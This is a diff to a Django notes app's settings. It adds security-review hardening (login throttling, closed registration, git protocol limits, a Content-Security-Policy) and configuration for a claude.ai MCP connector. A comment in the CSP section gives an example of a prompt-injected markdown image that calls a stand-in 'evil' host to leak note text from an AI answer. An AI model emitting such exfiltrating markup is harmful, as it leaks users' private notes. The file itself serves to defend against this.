@@ -72,6 +72,11 @@ LOGGING = {
             'level': 'INFO',
             'propagate': False,
         },
+        'core.auth': {               # throttled logins (security review S-3)
+            'handlers': ['system_file'],
+            'level': 'INFO',
+            'propagate': False,
+        },
     },
 }
 
@@ -330,3 +335,50 @@ ALLOWED_TAGS = [t.strip() for t in (os.getenv('ALLOWED_TAGS') or
                 'driving,cooking,sport,health,finance,planning,games,books,personal,obsidian,fun').split(',') if t.strip()]
 # REST API: requests per minute per token.
 API_RATE_LIMIT_PER_MINUTE = _env_int('API_RATE_LIMIT_PER_MINUTE', 60)
+# --- Night security review (docs/security/REVIEW.md) ------------------------------------
+# S-1: protocols git may use for vault remotes (GIT_ALLOW_PROTOCOL). Tests add "file" for local bare repos.
+VAULT_GIT_PROTOCOLS = os.getenv('VAULT_GIT_PROTOCOLS') or 'https'
+# S-2: a single-owner site: self-registration is off unless REGISTRATION_OPEN=True.
+REGISTRATION_OPEN = os.getenv('REGISTRATION_OPEN', 'False') == 'True'
+# S-3: failed password logins per 15 minutes before /login/ answers 429 (per client IP / per username).
+LOGIN_FAILS_PER_IP = _env_int('LOGIN_FAILS_PER_IP', 10)
+LOGIN_FAILS_PER_USER = _env_int('LOGIN_FAILS_PER_USER', 30)
+LOGIN_FAIL_WINDOW = _env_int('LOGIN_FAIL_WINDOW', 900)
+
+# S-4: Content-Security-Policy (Django's built-in middleware). Scripts only from our origin or with the
+# per-request nonce; images only from our origin, so a prompt-injected ![](https://evil/?q=…) in an AI
+# answer cannot leak note text. Inline style attributes stay allowed (Tailwind/CodeMirror set them).
+from django.utils.csp import CSP  # noqa: E402
+
+SECURE_CSP = {
+    'default-src': [CSP.SELF],
+    'script-src': [CSP.SELF, CSP.NONCE],
+    'style-src': [CSP.SELF, CSP.UNSAFE_INLINE],
+    'img-src': [CSP.SELF, 'data:', 'blob:', 'https:'],     # notes may show remote images
+    'font-src': [CSP.SELF, 'data:'],
+    'media-src': [CSP.SELF, 'blob:'],
+    'connect-src': [CSP.SELF],
+    'worker-src': [CSP.SELF],
+    'manifest-src': [CSP.SELF],
+    'frame-src': [CSP.SELF],
+    'object-src': [CSP.NONE],
+    'base-uri': [CSP.SELF],
+    'form-action': [CSP.SELF],
+    'frame-ancestors': [CSP.NONE],
+}
+# Pages that render AI answers (chat, home quick answer): own images only (see core.views.pages).
+SECURE_CSP_AI_PAGES = {**SECURE_CSP, 'img-src': [CSP.SELF, 'data:', 'blob:']}
+MIDDLEWARE.insert(1,'django.middleware.csp.ContentSecurityPolicyMiddleware')
+TEMPLATES[0]['OPTIONS']['context_processors'] += ['django.template.context_processors.csp',
+                                                  'core.views.utils.registration_context']
+
+# --- MCP connector for claude.ai (docs/CLAUDE_CONNECTOR.md) ------------------------------
+# Folders Claude may read but never write (comma-separated, vault-relative). Default: none —
+# the token's own write_paths and the archive-instead-of-delete rule already limit writes.
+MCP_READONLY_FOLDERS = _env_list('MCP_READONLY_FOLDERS', [])
+MCP_RATE_LIMIT_PER_MINUTE = _env_int('MCP_RATE_LIMIT_PER_MINUTE', 60)
+MCP_LOG_KEEP_DAYS = _env_int('MCP_LOG_KEEP_DAYS', 90)
+# search_notes also asks the vector index (False = word search only; writes still re-index, like the site).
+MCP_SEMANTIC_SEARCH = os.getenv('MCP_SEMANTIC_SEARCH', 'True') == 'True'
+# Browsers may only call /mcp from these origins (claude.ai calls server-side, without Origin).
+MCP_ALLOWED_ORIGINS = _env_list('MCP_ALLOWED_ORIGINS', ['https://claude.ai'])
